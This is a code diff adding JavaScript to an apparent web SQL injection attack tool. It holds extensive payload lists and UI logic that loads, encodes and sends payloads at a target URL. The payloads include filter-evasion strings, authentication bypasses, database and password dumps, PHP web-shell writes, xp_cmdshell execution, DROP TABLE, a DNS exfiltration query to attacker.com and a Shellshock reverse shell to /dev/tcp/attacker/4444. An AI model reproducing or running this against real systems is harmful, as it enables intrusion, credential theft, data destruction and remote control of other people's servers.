+                "%0AuNION%0AsELECT%0A",
+                "%23%0AuNION%23%0AsELECT%23%0A",
+                "%2f**%2funion%2f**%2fselect%2f**%2f",
+                "%252f%252a*/UNION%252f%252a /SELECT%252f%252a*/",
+                "/**8**/and/**8**/0/**8**/UniOn/**8**/sEleCt/**8**/",
+                "/*!50000Union*2f/*!00000Select*%2f0b",
+                "%55nion+%73elect", "%75nion %73elect",
+                "/*!50000%75%6e%69on*/ %73%65%6cect",
+                "/*!50000un0x696fn*/+/+/*!12345AlL*/(/*!50000se0x6c65ct*/+1)",
+                "/*!12345UniON*//**/(!/*!12345seLECT*//**/1)",
+                "UNION+ALL+SELECT", "AND+0+UNION+DISTINCT+SELECT",
+                "UniOn+distinctROW+SeLEct",
+                "AND+0+UNION/**/DISTINCTROW+SELECT",
+                "And/**/.0union/*%26*/distinctROW+select",
+                "un/**/ion+se/**/lect", "' UNION SELECT NULL-- -",
+                "' UNION SELECT NULL,NULL-- -",
+                "' UNION SELECT NULL,NULL,NULL-- -",
+                "' UNION ALL SELECT NULL,NULL,NULL-- -",
+                "' UNION SELECT version(),user(),database()-- -",
+                "' UNION SELECT table_name,NULL FROM information_schema.tables-- -",
+                "' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='users'-- -",
+                "' UNION SELECT username,password FROM users-- -"
+            ]
+        },
+        auth: {
+            label: "Auth Bypass",
+            payloads: [
+                "' OR '1'='1", "' OR '1'='1'--", "' OR '1'='1'/*",
+                "' OR 1=1--", "' OR 1=1#", "' OR 1=1/*",
+                "admin'--", "admin'#", "admin'/*",
+                "' OR 'x'='x", "') OR ('1'='1", "')) OR (('1'='1",
+                "1' OR '1'='1", "1 OR 1=1", "\" OR \"1\"=\"1",
+                "' OR 1=1 LIMIT 1--", "' OR 1-- -",
+                "' OR 1=1 AND ''='", "\"or 1=1 or \"\"=\"",
+                "admin') OR ('1'='1'-- -",
+                "' OR sleep(5)-- -", "1; SELECT 1=1",
+                "' HAVING 1=1--", "' GROUP BY 1--",
+                "' ORDER BY 1--", "0 OR 1=1",
+                "0; INSERT INTO users VALUES('hax','hax','hax@x.com',1)-- -"
+            ]
+        },
+        postgres: {
+            label: "PostgreSQL — Specific Payloads",
+            payloads: [
+                "'; SELECT pg_sleep(5)--",
+                "' AND 1=CAST(version() AS int)--",
+                "'; SELECT current_user--",
+                "' UNION SELECT NULL,version(),current_user--",
+                "'; SELECT table_name FROM information_schema.tables--",
+                "'; SELECT column_name FROM information_schema.columns WHERE table_name='users'--",
+                "'; COPY (SELECT '') TO PROGRAM 'id'--",
+                "'; COPY users TO '/tmp/out.txt'--",
+                "'; SELECT lo_export(lo_create(0),'/var/www/html/shell.php')--",
+                "' AND CAST(version() AS int)--",
+                "'; CREATE TABLE shell(cmd text)--",
+                "' UNION SELECT NULL,pg_read_file('/etc/passwd'),NULL--",
+                "'; SELECT dblink_connect('host=attacker port=4444 dbname=test user=test password=test')--",
+                "'; DROP TABLE users--",
+                "'; ALTER USER postgres PASSWORD 'hacked'--",
+                "' AND (SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END)--",
+                "'; SELECT string_agg(username||':'||password,',') FROM users--"
+            ]
+        },
+        priv: {
+            label: "User Privileges & Data Extraction",
+            payloads: [
+                "' UNION SELECT user(),@@version,database()-- -",
+                "' UNION SELECT grantee,privilege_type,NULL FROM information_schema.role_table_grants-- -",
+                "' UNION SELECT user,authentication_string,NULL FROM mysql.user-- -",
+                "' UNION SELECT host,user,password FROM mysql.user-- -",
+                "' UNION SELECT NULL,GROUP_CONCAT(schema_name),NULL FROM information_schema.schemata-- -",
+                "' UNION SELECT NULL,GROUP_CONCAT(table_name),NULL FROM information_schema.tables WHERE table_schema=database()-- -",
+                "' UNION SELECT NULL,GROUP_CONCAT(column_name),NULL FROM information_schema.columns WHERE table_name='users'-- -",
+                "'; GRANT ALL PRIVILEGES ON *.* TO 'root'@'%' IDENTIFIED BY 'toor'-- -",
+                "'; UPDATE users SET password=MD5('hacked') WHERE username='admin'-- -",
+                "' UNION SELECT NULL,LOAD_FILE('/etc/passwd'),NULL-- -",
+                "' INTO OUTFILE '/var/www/html/shell.php' LINES TERMINATED BY '<?php system($_GET[\"c\"]);?>'-- -",
+                "' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='admin')='a'-- -",
+                "' AND LENGTH((SELECT password FROM users WHERE username='admin'))>5-- -",
+                "'; FLUSH PRIVILEGES-- -"
+            ]
+        },
+        admin: {
+            label: "Admin Finder — Common Admin Paths",
+            payloads: [
+                "/admin", "/admin/", "/admin.php", "/admin.html",
+                "/administrator", "/administrator/", "/administrator/index.php",
+                "/admincp", "/admin_area", "/bb-admin", "/adminLogin",
+                "/admin_login", "/admin_area/login.php", "/admin_area/index.php",
+                "/admin/account.php", "/admin/index.php", "/admin/login.php",
+                "/admin/admin.php", "/_admin", "/secret", "/secret/index.php",
+                "/admin1", "/admin2", "/admin3", "/admin4", "/admin5",
+                "/user/admin", "/panel", "/cpanel", "/webadmin",
+                "/siteadmin", "/siteadmin/index.php", "/siteadmin/login.php",
+                "/login", "/login.php", "/wp-admin", "/wp-login.php",
+                "/phpmyadmin", "/myadmin", "/mysql", "/mysqladmin",
+                "/pma", "/dbadmin", "/sqlmanager", "/mysqlmanager",
+                "/controlpanel", "/control", "/dashboard",
+                "/../admin", "/...//admin", "/admin/admin.html"
+            ]
+        },
+        webtools: {
+            label: "Web Tools — Utility Queries",
+            payloads: [
+                "Hash Decrypter — MD5: ' UNION SELECT MD5('test'),NULL-- -",
+                "Hash Decrypter — SHA1: ' UNION SELECT SHA1('test'),NULL-- -",
+                "Reverse IP — SELECT host FROM information_schema.processlist",
+                "Sub-Domain — ' UNION SELECT NULL,LOAD_FILE(CONCAT('/etc/hosts')),NULL-- -",
+                "SQLi Scanner — ?id=1'",
+                "SQLi Scanner — ?id=1 AND 1=1-- -",
+                "SQLi Scanner — ?id=1 AND 1=2-- -",
+                "WAF Check — ' UNION/**/SELECT/**/NULL-- -",
+                "Server Info — ' UNION SELECT @@hostname,@@datadir,@@basedir-- -",
+                "DB Version — ' UNION SELECT @@version,NULL,NULL-- -",
+                "Current User — ' UNION SELECT current_user(),NULL,NULL-- -",
+                "File Read — ' UNION SELECT LOAD_FILE('/etc/passwd'),NULL,NULL-- -",
+                "Write File — ' INTO OUTFILE '/tmp/test.txt' FIELDS TERMINATED BY '\\n'-- -",
+                "Port Scan via DNS — LOAD_FILE(CONCAT('\\\\\\\\',@@version,'.attacker.com\\\\a'))-- -"
+            ]
+        },
+        useragent: {
+            label: "User-Agent Injection Strings",
+            payloads: [
+                "' OR 1=1-- - (in User-Agent header)",
+                "Mozilla/5.0' OR '1'='1",
+                "' UNION SELECT NULL,NULL,NULL-- -",
+                "' AND SLEEP(5)-- -",
+                "'; DROP TABLE sessions-- -",
+                "1' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version())))-- -",
+                "python-requests/2.28", "Googlebot/2.1", "curl/7.68.0",
+                "sqlmap/1.7 (https://sqlmap.org)", "Nikto/2.1.6",
+                "() { :; }; /bin/bash -i >& /dev/tcp/attacker/4444 0>&1",
+                "Mozilla/5.0 ${7*7}", "Mozilla/5.0 {{7*7}}",
+                "<script>alert(1)<\/script>", "'><img src=x onerror=alert(1)>"
+            ]
+        }
+    };
+
+    // ═══ ADDITIONAL PAYLOAD CATEGORIES ═══
+    Object.assign(PAYLOAD_CATS, {
+        column_count: {
+            label: "Column Count", payloads: [
+                "ORDER BY 1", "ORDER BY 2", "ORDER BY 3", "ORDER BY 4", "ORDER BY 5",
+                "ORDER BY 6", "ORDER BY 7", "ORDER BY 8", "ORDER BY 9", "ORDER BY 10",
+                "GROUP BY 1", "GROUP BY 2", "GROUP BY 3", "GROUP BY 4", "GROUP BY 5",
+                "ORDER BY 1,2,3", "ORDER BY 1,2,3,4", "ORDER BY 1,2,3,4,5",
+                "GROUP BY 1,2,3", "GROUP BY 1,2,3,4", "GROUP BY 1,2,3,4,5",
+                "ORDER BY 1-- -", "ORDER BY 2-- -", "ORDER BY 3-- -", "ORDER BY 4-- -",
+                "ORDER BY 5-- -", "ORDER BY 10-- -", "ORDER BY 15-- -", "ORDER BY 20-- -"
+            ]
+        },
+        union_stmts: {
+            label: "Union Statements", payloads: [
+                "UNION SELECT 1,2,3", "UNION SELECT 1,2,3,4", "UNION SELECT 1,2,3,4,5",
+                "4X METHOD — UNION SELECT 1,2,3 UNION SELECT 4,5,6",
+                "UNION SELECT null,null,null", "UNION SELECT null,null,null,null",
+                "UNION SELECT '1','2','3'", "UNION SELECT '1','2','3','4'",
+                "UNION(SELECT(1))", "UNION(SELECT(1,2,3))",
+                "UNION SELECT BOF", "UNION SELECT EOF",
+                "JOIN METHOD — ' JOIN (SELECT 1,2,3)a-- -",
+                "UNION SELECT 0X (HAXOR) — UNION SELECT 0x31,0x32,0x33",
+                "UNION SELECT ~1,~2,~3",
+                "' UNION SELECT NULL,NULL,NULL-- -",
+                "' UNION ALL SELECT NULL,NULL,NULL-- -",
+                "' UNION SELECT version(),user(),database()-- -",
+                "' UNION SELECT @@version,@@user,@@datadir-- -",
+                "' UNION SELECT table_name,NULL FROM information_schema.tables-- -",
+                "' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name=0x7573657273-- -"
+            ]
+        },
+        basic_stmts: {
+            label: "Basic Statements", payloads: [
+                "' OR 1=1-- -", "' OR '1'='1", "' OR 'a'='a", "' OR 1-- -",
+                "' AND 1=1-- -", "' AND 1=2-- -", "' AND '1'='1", "' AND '1'='2",
+                "1'", "1''", "1\"", "1\\'", "1\\\"", "1`",
+                "' OR 1=1#", "' OR 1=1/*", "' OR 1=1\n", "' OR 1=1\r\n",
+                "1 OR 1=1", "1 AND 1=1", "1 AND 1=2",
+                "'; SELECT 1-- -", "'; SELECT sleep(5)-- -",
+                "' HAVING 1=1-- -", "' HAVING '1'='1", "' GROUP BY 1-- -",
+                "' ORDER BY 1-- -", "' LIMIT 1-- -",
+                "admin'-- -", "admin'#", "admin'/*", "admin\"-- -"
+            ]
+        },
+        dios: {
+            label: "DIOS — Dump In One Shot (30 Queries)", payloads: [
+                "' UNION SELECT (SELECT(@x)FROM(SELECT(@x:=0x00),(SELECT(@x)FROM(information_schema.columns)WHERE(@x)IN(@x:=CONCAT(0x20,@x,0x3C62723E,table_name,0x3a,column_name))))x),2-- -",
+                "' UNION SELECT (SELECT GROUP_CONCAT(table_name,0x3a,column_name SEPARATOR '<br>') FROM information_schema.columns),2-- -",
+                "' UNION SELECT GROUP_CONCAT(schema_name SEPARATOR '<br>') FROM information_schema.schemata-- -",
+                "' UNION SELECT GROUP_CONCAT(table_name SEPARATOR '<br>') FROM information_schema.tables WHERE table_schema=database()-- -",
+                "' UNION SELECT GROUP_CONCAT(column_name SEPARATOR '<br>') FROM information_schema.columns WHERE table_name=0x7573657273-- -",
+                "' UNION SELECT GROUP_CONCAT(username,0x3a,password SEPARATOR '<br>') FROM users-- -",
+                "' UNION SELECT GROUP_CONCAT(user,0x3a,authentication_string SEPARATOR '<br>') FROM mysql.user-- -",
+                "' UNION SELECT CONCAT(username,0x3a,password) FROM users LIMIT 1-- -",
+                "' UNION SELECT CONCAT(user(),0x7c,version(),0x7c,database())-- -",
+                "' UNION SELECT CONCAT(0x7e,user(),0x7e,version(),0x7e,database(),0x7e)-- -",
+                "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT GROUP_CONCAT(table_name) FROM information_schema.tables WHERE table_schema=database())))-- -",
+                "' AND UPDATEXML(1,CONCAT(0x7e,(SELECT GROUP_CONCAT(column_name) FROM information_schema.columns WHERE table_name=0x7573657273)),1)-- -",
+                "' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT database()),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+                "' UNION SELECT LOAD_FILE('/etc/passwd')-- -",
+                "' INTO OUTFILE '/var/www/html/dump.php' LINES TERMINATED BY '<?php system($_GET[c]);?>'-- -",
+                "' UNION SELECT NULL,CONCAT(table_name,0x7c,column_name) FROM information_schema.columns-- -",
+                "' UNION SELECT NULL,(SELECT GROUP_CONCAT(id,0x3a,username,0x3a,password) FROM users)-- -",
+                "' UNION SELECT NULL,@@global.secure_file_priv-- -",
+                "' UNION SELECT NULL,@@datadir-- -",
+                "' UNION SELECT NULL,@@basedir-- -",
+                "' UNION SELECT NULL,@@hostname-- -",
+                "' UNION SELECT NULL,@@version_compile_os-- -",
+                "' UNION SELECT NULL,user()-- -",
+                "' UNION SELECT NULL,current_user()-- -",
+                "' UNION SELECT NULL,version()-- -",
+                "' UNION SELECT NULL,database()-- -",
+                "' UNION SELECT NULL,schema()-- -",
+                "' UNION SELECT NULL,system_user()-- -",
+                "' UNION SELECT NULL,session_user()-- -",
+                "' UNION SELECT NULL,@@global.sql_mode-- -"
+            ]
+        },
+        order_bypass: {
+            label: "Order By Bypass", payloads: [
+                "/*!50000ORDER*/", "/*!50000ORDER/**_**/*/",
+                "/*!50000GROUP*/", "/*!50000GROUP/**_**/*/",
+                "/*!50000BY*/", "/*!50000BY/**_**/*/",
+                "/**/ORDER/**/BY/**/100",
+                "%23%0AORDER%23%0ABY%23%0A100",
+                "%0AORDER%0ABY%0A100",
+                "%2f**%2fORDER%2f**%2fBY%2f**%2f100",
+                "/*!order/**/by*/1",
+                "ORDER+BY+100+ASC",
+                "/*!50000ORDER*/+/+/*!50000BY*/+100",
+                "/*!50000GROUP*/+/+/*!50000BY*/+100",
+                "AND+MOD(52,12)+/+/*!50000ORDER*/+BY+100",
+                "AND+MOD(52,12)+/+/*!50000GROUP*/+BY+100",
+                "AND+MOD(29,9)+/+/*!50000ORDER/**_**/+/+/*!50000BY/**_**/+100",
+                "/*!12345ORDER*/+/+/*!12345BY*/+100",
+                "ORDER BY/**_**/100",
+                "ORDER BY/**_**/1", "ORDER BY/**_**/2", "ORDER BY/**_**/3"
+            ]
+        },
+        waf_bypass_cat: {
+            label: "WAF Bypass Keywords", payloads: [
+                "/**/", "/**_**/", "%0A", "%0B", "%23%0A",
+                "distinct", "distinctROW",
+                "/*!50000CoNcAt*/()", "/*!50000CoNcAt/**_**/*/()", "/*!50000GROUP_CONCAT*/()", "CONCAT_WS()",
+                "/*!50000FROM*/", "/*!50000WHERE*/", "/*!50000INFORMATION_SCHEMA*/",
+                "information_schem\\a.columns", "/*!50000table_name*/", "/*!50000column_name*/",
+                "unhex(hex(your_value))", "uncompress(compress(your_value))",
+                "CONVERT(your_value+USING+ascii)", "cast(your_value+as+char)",
+                "aes_decrypt(aes_encrypt(your_value,1),1)", "binary(your_value)",
+                "CONVERT(your_value+USING+latin1)", "CONVERT(your_value+USING+latin2)",
+                "CONVERT(your_value+USING+latin5)", "CONVERT(your_value+USING+utf8)"
+            ]
+        },
+        error_based: {
+            label: "Error Based SQLi", payloads: [
+                "' AND EXTRACTVALUE(1,CONCAT(0x7e,version()))-- -",
+                "' AND EXTRACTVALUE(1,CONCAT(0x7e,database()))-- -",
+                "' AND EXTRACTVALUE(1,CONCAT(0x7e,user()))-- -",
+                "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT table_name FROM information_schema.tables WHERE table_schema=database() LIMIT 1)))-- -",
+                "' AND UPDATEXML(1,CONCAT(0x7e,version()),1)-- -",
+                "' AND UPDATEXML(1,CONCAT(0x7e,(SELECT database())),1)-- -",
+                "' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT version()),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+                "' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT database()),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+                "') AND EXTRACTVALUE(1,CONCAT(0x7e,version()))-- -",
+                "1 AND EXTRACTVALUE(1,CONCAT(0x7e,version()))-- -"
+            ]
+        },
+        xpath: {
+            label: "XPath Injection", payloads: [
+                "' or '1'='1", "' or ''='", "x' or 1=1 or 'x'='y",
+                "' or 1=1 or ''='", "x' or name()='username' or 'x'='y",
+                "' and count(/*)=1 and '1'='1", "' and count(/*)=2 and '1'='1",
+                "' and string-length(name(/*[1]))=6 and '1'='1",
+                "' and substring(name(/*[1]),1,1)='a' and '1'='1",
+                "' and contains(name(/*[1]),'users') and '1'='1",
+                "') or ('x'='x", "' or 1=1] | //user[name()='"
+            ]
+        },
+        mssql_cat: {
+            label: "MSSQL Specific", payloads: [
+                "'; WAITFOR DELAY '0:0:5'-- -", "'; EXEC xp_cmdshell('whoami')-- -",
+                "'; EXEC xp_cmdshell('net user')-- -",
+                "'; EXEC sp_configure 'show advanced options',1;RECONFIGURE-- -",
+                "'; EXEC sp_configure 'xp_cmdshell',1;RECONFIGURE-- -",
+                "' UNION SELECT NULL,@@version,NULL-- -",
+                "' UNION SELECT NULL,db_name(),NULL-- -",
+                "' UNION SELECT NULL,name,NULL FROM sys.databases-- -",
+                "' UNION SELECT NULL,name,NULL FROM sys.tables-- -",
+                "' UNION SELECT NULL,column_name,NULL FROM information_schema.columns WHERE table_name='users'-- -",
+                "' AND 1=CONVERT(int,@@version)-- -",
+                "' AND 1=CONVERT(int,db_name())-- -",
+                "'; INSERT INTO users VALUES('hax','hax')-- -",
+                "'; DROP TABLE users-- -", "'; SHUTDOWN-- -"
+            ]
+        },
+        double_query: {
+            label: "Double Query Injection", payloads: [
+                "' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT database()),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+                "' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT user()),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+                "' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT version()),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+                "' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT table_name FROM information_schema.tables WHERE table_schema=database() LIMIT 1),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+                "') AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT database()),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+                "1 AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT database()),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -"
+            ]
+        }
+    });
+
+
+    function showCat(key) {
+        var cat = PAYLOAD_CATS[key];
+        if (!cat) return;
+        var panel = document.getElementById('payloadCatPanel');
+        var title = document.getElementById('payloadCatTitle');
+        var list = document.getElementById('payloadCatList');
+        title.textContent = "[ " + cat.label + " ] — " + cat.payloads.length + " payloads";
+        list.innerHTML = "";
+        // Add copy-all button
+        var copyAllBtn = document.createElement('button');
+        copyAllBtn.className = 'hb-btn';
+        copyAllBtn.textContent = 'Copy All';
+        copyAllBtn.style.cssText = 'color:#22c55e; margin-bottom:6px;';
+        copyAllBtn.onclick = function () {
+            var allP = cat.payloads.join('\n');
+            navigator.clipboard.writeText(allP).then(function () { _log('[✓] Copied all ' + cat.payloads.length + ' payloads.', 'var(--neon-success)'); });
+        };
+        list.appendChild(copyAllBtn);
+        cat.payloads.forEach(function (p) {
+            var el = document.createElement('div');
+            el.className = 'cat-payload-item';
+            el.textContent = p;
+            el.title = "Click to load into editor";
+            el.onclick = function () {
+                document.getElementById('customPayload').value = p;
+                _clearLogs();
+                _log("[✓] Loaded: " + p, "var(--neon-blue)");
+                document.getElementById('customPayload').scrollIntoView({ behavior: 'smooth', block: 'center' });
+            };
+            list.appendChild(el);
+        });
+        panel.style.display = 'block';
+    }
+
+
+    // ─── HackBar Control Functions ───────────────────────────────────────
+    var _hbHistory = [], _hbHistIdx = -1, _hbAbort = null;
+
+    function hackbarNav(dir) {
+        _hbHistIdx = Math.max(0, Math.min(_hbHistory.length - 1, _hbHistIdx + dir));
+        if (_hbHistory[_hbHistIdx]) document.getElementById('customPayload').value = _hbHistory[_hbHistIdx];
+    }
+    function hackbarReload() { executeSinglePayload(); }
+    function hackbarStop() { if (_hbAbort) { _hbAbort.abort(); _log("[!] Request aborted.", "var(--neon-warning)"); } }
+    function hackbarCopy() {
+        var v = document.getElementById('customPayload').value;
+        navigator.clipboard.writeText(v).then(function () { _log("[✓] Copied: " + v, "var(--neon-blue)"); });
+    }
+    function hackbarPaste() {
+        navigator.clipboard.readText().then(function (t) { document.getElementById('customPayload').value = t; _log("[✓] Pasted from clipboard.", "var(--neon-blue)"); });
+    }
+    function toggleReplacePanel() {
+        var p = document.getElementById('replacePanel');
+        p.style.display = p.style.display === 'none' ? 'block' : 'none';
+        document.getElementById('replaceToggleBtn').classList.toggle('hb-active');
+    }
+    function toggleFindPanel() {
+        var p = document.getElementById('findPanel');
+        p.style.display = p.style.display === 'none' ? 'block' : 'none';
+    }
+    function togglePostData() {
+        var p = document.getElementById('postBodyPanel'), btn = document.getElementById('postDataBtn');
+        var on = p.style.display === 'none';
+        p.style.display = on ? 'block' : 'none';
+        btn.textContent = on ? 'Post Data: ON' : 'Post Data: Off';
+        btn.style.color = on ? '#22c55e' : '';
+    }
+    function toggleTamperData() {
+        var p = document.getElementById('tamperPanel'), btn = document.getElementById('tamperDataBtn');
+        var on = p.style.display === 'none';
+        p.style.display = on ? 'block' : 'none';
+        btn.textContent = on ? 'Tamper Data: ON' : 'Tamper Data: Off';
+        btn.style.color = on ? '#f59e0b' : '';
+    }
+    function doReplace(mode) {
+        var el = document.getElementById('customPayload');
+        var v = el.value;
+        if (!v) return _log("[!] Payload editor is empty.", "var(--neon-warning)");
+        var r = v;
+        if (mode === 'url') r = encodeURIComponent(v);
+        else if (mode === 'url_d') r = decodeURIComponent(v);
+        else if (mode === 'b64') r = btoa(v);
+        else if (mode === 'b64_d') r = atob(v);
+        else if (mode === 'hex') r = Array.from(v).map(function (c) { return c.charCodeAt(0).toString(16).padStart(2, '0'); }).join('');
+        else if (mode === 'hex_d') r = v.replace(/([0-9a-fA-F]{2})/g, function (m) { return String.fromCharCode(parseInt(m, 16)); });
+        else if (mode === 'binary') r = Array.from(v).map(function (c) { return c.charCodeAt(0).toString(2).padStart(8, '0'); }).join(' ');
+        else if (mode === 'ascii') r = Array.from(v).map(function (c) { return c.charCodeAt(0); }).join(',');
+        else if (mode === 'comment') r = v.replace(/ /g, '/**/');
+        else if (mode === 'upper') r = v.toUpperCase();
+        else if (mode === 'lower') r = v.toLowerCase();
+        el.value = r;
+        _log("[✓] Converted [" + mode + "]: " + r, "var(--neon-blue)");
+    }
+    function doFind() {
+        var term = document.getElementById('findInput').value.toLowerCase();
+        if (!term) return;
+        var logs = document.querySelectorAll('#hackbarLogs div');
+        var found = 0;
+        logs.forEach(function (d) {
+            if (d.textContent.toLowerCase().includes(term)) {
+                d.style.background = 'rgba(234,179,8,0.2)';
+                d.style.borderLeft = '2px solid #eab308';
+                found++;
+            } else { d.style.background = ''; d.style.borderLeft = ''; }
+        });
+        _log("[*] Found " + found + " matches for: " + term, "var(--neon-warning)");
+    }
+    function clearFind() {
+        document.querySelectorAll('#hackbarLogs div').forEach(function (d) { d.style.background = ''; d.style.borderLeft = ''; });
+    }
+    async function hackbarViewSource() {
+        var d = getReqData();
+        if (!d.url) return alert("Target URL required!");
+        _clearLogs();
+        _log("[*] Fetching raw source: " + d.url);
+        try {
+            var res = await fetch("/api/sql/exec_payload", {
+                method: "POST", headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ url: d.url, param: d.param, method: "GET", payload: "", headers: d.headers })
+            });
+            var data = await res.json();
+            if (data.html) {
+                document.getElementById('liveBrowserContainer').style.display = 'block';
+                var src = data.html.replace(/</g, '&lt;').replace(/>/g, '&gt;');
+                document.getElementById('liveBrowserIframe').srcdoc = '<html><body style="background:#000;color:#0f0;font-family:monospace;font-size:0.75rem;padding:10px;white-space:pre-wrap;">' + src + '</body></html>';
+                _log("[+] Source loaded: " + data.response_size + " bytes | Status: " + data.status_code, "var(--neon-success)");
+            } else if (data.error) { _log("[!] " + data.error, "var(--neon-danger)"); }
+        } catch (e) { _log("[!] " + e, "var(--neon-danger)"); }
+    }
+    // Helper to safely escape HTML strings in report tables
+    function _esc(s){ if(!s) return ''; return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;'); }
+
+    function _buildAutoScanReport(data) {
+        var cats = data.results_by_category||{};
+        var catNames = Object.keys(cats);
+        var panel = document.createElement('div');
+        panel.id = 'autoScanReport';
+        panel.style.cssText = 'margin-top:20px;background:rgba(0,2,14,0.97);border:1px solid rgba(96,165,250,0.25);border-radius:8px;overflow:hidden;font-family:monospace;';
+
+        var CAT_META = {
+            "Error":        {icon:"🔴",color:"#ef4444",label:"Error-Based"},
+            "Boolean":      {icon:"🟠",color:"#f97316",label:"Boolean-Based Blind"},
+            "Union":        {icon:"🟡",color:"#eab308",label:"UNION-Based"},
+            "Time":         {icon:"🟣",color:"#a855f7",label:"Time-Based Blind"},
+            "OOB":          {icon:"🟤",color:"#94a3b8",label:"Out-of-Band (OOB)"},
+            "WAF-Bypass":   {icon:"🔵",color:"#3b82f6",label:"WAF Bypass"},
+            "Admin-Finder": {icon:"🟢",color:"#22c55e",label:"Admin / Auth Bypass"},
+            "DBMS-Enum":    {icon:"🩷",color:"#ec4899",label:"DBMS Enumeration"},
+        };
+
+        var vulnColor = data.total_hits>0?"#ef4444":"#22c55e";
+        var statusTxt = data.total_hits>0?"⚡ VULNERABLE — "+data.total_hits+" FINDING(S)":"✓ CLEAN — No SQLi Detected";
+        panel.innerHTML =
+            '<div style="padding:14px 18px;background:rgba(96,165,250,0.08);border-bottom:1px solid rgba(96,165,250,0.15);">'+
+            '<div style="font-size:1rem;font-weight:bold;color:#e2e8f0;letter-spacing:0.5px;"><span style="color:var(--neon-blue)">▶</span> FULL AUTO SCAN — CLASSIFIED RESULTS ⚡ PARALLEL ENGINE</div>'+
+            '<div style="margin-top:8px;display:flex;gap:16px;flex-wrap:wrap;font-size:0.78rem;">'+
+            '<span style="color:#94a3b8">Target: <span style="color:#e2e8f0">'+_esc(data.url)+'</span></span>'+
+            '<span style="color:#94a3b8">Param: <span style="color:#e2e8f0">'+_esc(data.param)+'</span></span>'+
+            '<span style="color:#94a3b8">Tested: <span style="color:#e2e8f0">'+data.tested+'</span></span>'+
+            '<span style="color:#94a3b8">WAF: <span style="color:'+(data.waf_detected?'#f59e0b':'#22c55e')+'">'+(data.waf_detected?'⚠ DETECTED':'Not detected')+'</span></span>'+
+            '<span style="font-weight:bold;color:'+vulnColor+'">'+statusTxt+'</span>'+
+            '</div></div>';
+
+        if (catNames.length===0) {
+            panel.innerHTML += '<div style="padding:20px;color:#64748b;text-align:center;font-size:0.85rem;">No vulnerabilities found. Try Heavy Engine (sqlmap) or WAF bypass mode.</div>';
+        } else {
+            // Tab bar
+            var tabBar = document.createElement('div');
+            tabBar.style.cssText = 'display:flex;flex-wrap:wrap;gap:5px;padding:10px 14px;border-bottom:1px solid rgba(255,255,255,0.06);background:rgba(0,0,0,0.3);';
+            catNames.forEach(function(cat,i){
+                var m = CAT_META[cat]||{icon:"⚫",color:"#94a3b8",label:cat};
+                var tab = document.createElement('button');
+                tab.className='asr-tab'; tab.dataset.cat=cat;
+                tab.style.cssText='padding:4px 11px;border-radius:4px;border:1px solid '+m.color+'44;background:'+(i===0?m.color+'22':'transparent')+';color:'+m.color+';font-size:0.72rem;cursor:pointer;font-family:monospace;font-weight:bold;transition:all 0.15s;';
+                tab.textContent=m.icon+' '+m.label+' ('+cats[cat].length+')';
+                tab.onclick=function(){
+                    document.querySelectorAll('#autoScanReport .asr-tab').forEach(function(t){
+                        var tc=CAT_META[t.dataset.cat]||{color:'#94a3b8'};
+                        t.style.background='transparent'; t.style.borderColor=tc.color+'44';
+                    });
+                    this.style.background=m.color+'22'; this.style.borderColor=m.color;
+                    document.querySelectorAll('#autoScanReport .asr-pane').forEach(function(p){p.style.display='none';});
+                    var pane=document.getElementById('asr-pane-'+cat); if(pane) pane.style.display='block';
+                };
+                tabBar.appendChild(tab);
+            });
+            panel.appendChild(tabBar);
+
+            // Panes
+            catNames.forEach(function(cat,i){
+                var m = CAT_META[cat]||{icon:"⚫",color:"#94a3b8",label:cat};
+                var hits = cats[cat];
+                var pane = document.createElement('div');
+                pane.id='asr-pane-'+cat; pane.className='asr-pane';
+                pane.style.cssText='display:'+(i===0?'block':'none')+';padding:14px 18px;';
+
+                var uc = hits[0]?hits[0].use_case:'';
+                pane.innerHTML=
+                    '<div style="margin-bottom:12px;padding:9px 13px;background:'+m.color+'11;border-left:3px solid '+m.color+';border-radius:0 4px 4px 0;">'+
+                    '<div style="color:'+m.color+';font-weight:bold;font-size:0.82rem;margin-bottom:3px;">'+m.icon+' '+m.label+' — '+hits.length+' payload(s) confirmed</div>'+
+                    '<div style="color:#94a3b8;font-size:0.75rem;line-height:1.5;">'+_esc(uc)+'</div></div>';
+
+                hits.forEach(function(h,hi){
+                    var sevColor = h.severity==='CRITICAL'?'#ff2d55':h.severity==='HIGH'?'#ef4444':'#eab308';
+                    var row = document.createElement('div');
+                    row.style.cssText='margin-bottom:9px;background:rgba(255,255,255,0.03);border:1px solid rgba(255,255,255,0.07);border-radius:5px;overflow:hidden;';
+                    var loadPayload = JSON.stringify(h.payload);
+                    row.innerHTML=
